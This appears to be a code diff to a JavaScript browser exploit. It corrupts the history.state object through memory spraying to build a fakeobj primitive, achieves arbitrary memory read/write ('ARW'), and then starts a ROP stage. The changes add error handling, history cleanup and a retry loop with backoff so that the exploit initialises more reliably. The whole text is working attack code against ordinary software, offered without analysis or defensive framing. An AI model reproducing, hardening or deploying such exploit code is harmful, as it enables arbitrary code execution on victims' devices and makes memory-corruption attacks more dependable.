@@ -18,7 +18,9 @@ const mem = {
   },
   free_all() {
     for (const ab of this.allocs) {
-      ab.free(); // fix to avoid crash
+      try {
+        ab.free(); // fix to avoid crash
+      } catch (_) {}
     }
 
     this.allocs.clear();
@@ -50,6 +52,12 @@ const arw = {
   leak_addr: undefined,
   master: new Uint32Array(6),
   victim: new DataView(new ArrayBuffer(0x30)),
+  reset_history() {
+    if (is_worker) return;
+    try {
+      history.replaceState(null, '');
+    } catch (_) {}
+  },
   init() {
     logger.info('Initiate ARW...');
 
@@ -132,14 +140,19 @@ const arw = {
 
         spray_2_u32.set(spray_1_u32);
 
-        history.replaceState(crafted, '');
-        const corrupted = history.state;
-
-        if (corrupted.length !== 0x50001) {
-          throw new Error('fakeobj failed !!');
+        let corrupted;
+        try {
+          history.replaceState(crafted, '');
+          corrupted = history.state;
+        } finally {
+          try {
+            history.replaceState(null, '');
+          } catch (_) {}
         }
 
-        history.replaceState(null, '');
+        if (!corrupted || corrupted.length !== 0x50001) {
+          throw new Error('fakeobj failed !!');
+        }
 
         return corrupted[2];
       }
@@ -209,6 +222,29 @@ const arw = {
     impl.fix_victim();
 
     logger.info('Achieved ARW !!');
+  },
+  async init_async(maxAttempts = 5, baseDelayMs = 60) {
+    let lastError;
+
+    for (let attempt = 1; attempt <= maxAttempts; attempt++) {
+      try {
+        this.init();
+        return;
+      } catch (err) {
+        lastError = err;
+        const msg = err?.message ?? String(err);
+        logger.info(`ARW init attempt ${attempt}/${maxAttempts} failed: ${msg}`);
+
+        this.reset_history();
+        mem.free_all();
+
+        if (attempt < maxAttempts) {
+          await sleep(baseDelayMs * attempt);
+        }
+      }
+    }
+
+    throw lastError ?? new Error('ARW init failed after retries !!');
   },
   view(addr) {
     if (addr.eq(0)) {
@@ -1030,7 +1066,7 @@ function notify(msg) {
 async function userland_main() {
   logger.info('===USERLAND===');
 
-  arw.init();
+  await arw.init_async();
   rop.init();
 
   const pid = fn.getpid.invoke();
